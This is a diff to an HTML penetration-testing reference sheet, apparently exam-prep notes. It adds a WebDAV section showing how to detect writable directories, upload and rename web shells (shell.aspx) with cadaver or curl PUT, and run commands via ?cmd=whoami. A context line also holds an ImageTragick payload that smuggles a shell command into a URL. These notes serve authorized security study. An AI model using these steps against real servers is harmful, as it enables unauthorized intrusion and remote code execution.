@@ -585,6 +585,33 @@ viewbox 0 0 640 480
 fill 'url(https://$LHOST/x.png"|id;")'   # canonical ImageTragick form — $LHOST, not 127.0.0.1; verify pre-exam
 pop graphic-context
 </code></pre>
+<h3>WebDAV — davtest finds it, cadaver uses it</h3>
+<p><b>What cadaver is:</b> an interactive, FTP-like command-line client for WebDAV (the HTTP file-sharing extension: PROPFIND/PUT/GET/DELETE/MOVE). Where a normal upload form is one fixed door, a writable WebDAV directory is a whole filing cabinet you can browse, upload into, rename inside and delete from. <b>Priority:</b> conditional — only when DAV shows up (OPTIONS returns PUT/MOVE/PROPFIND, a <code>DAV:</code> header, or a /webdav-style path). davtest answers "can I upload and execute, and which extensions?"; cadaver is how you then work the directory by hand.</p>
+<pre class="ref-code"><code class="language-bash"># 1) Confirm DAV + writable methods first (harmless):
+curl -s -i -X OPTIONS http://$IP/webdav/ | grep -iE 'allow:|dav:'
+#    PUT + MOVE in Allow = writable WebDAV. No DAV header/methods = move on.
+
+# 2) davtest — which extensions upload AND execute? (-auth user:pass if needed)
+davtest -url http://$IP/webdav/
+davtest -url http://$IP/webdav/ -auth "$USER:$PASS"
+#    Read it as: PUT x SUCCEED + EXECUTE = that extension runs. Uploadable but
+#    not executable still matters (stored files, config overwrite, MOVE trick).
+
+# 3) cadaver — work it by hand (prompts for credentials if the server asks):
+cadaver http://$IP/webdav/
+#    Inside cadaver (dav:/webdav/&gt; prompt):
+#      ls                          list the directory
+#      put shell.aspx              upload (extension davtest proved executable)
+#      put shell.txt               upload harmless name first if .aspx/.php is blocked…
+#      move shell.txt shell.aspx   …then rename server-side (MOVE bypass)
+#      get web.config              download interesting files
+#      delete shell.aspx           clean up your test files
+#      quit
+
+# 4) No cadaver needed for one file — curl PUT does the same job:
+curl -T shell.aspx http://$IP/webdav/shell.aspx -u "$USER:$PASS"
+curl http://$IP/webdav/shell.aspx?cmd=whoami   # prove execution, then bank it</code></pre>
+<div class="ref-note"><b>Reading the result:</b> upload success alone is not code execution — fetch the file back and confirm it ran (whoami/id output, not source code). IIS/WebDAV usually means .asp/.aspx; Apache mod_dav usually .php. Delete test shells after proof and note the exact DAV path + credentials used for the report.</div>
 </details>
 <details id="ref-6-5-command-injection-full-bypass-arsenal">
 <summary>6.5 Command Injection — Full Bypass Arsenal</summary>
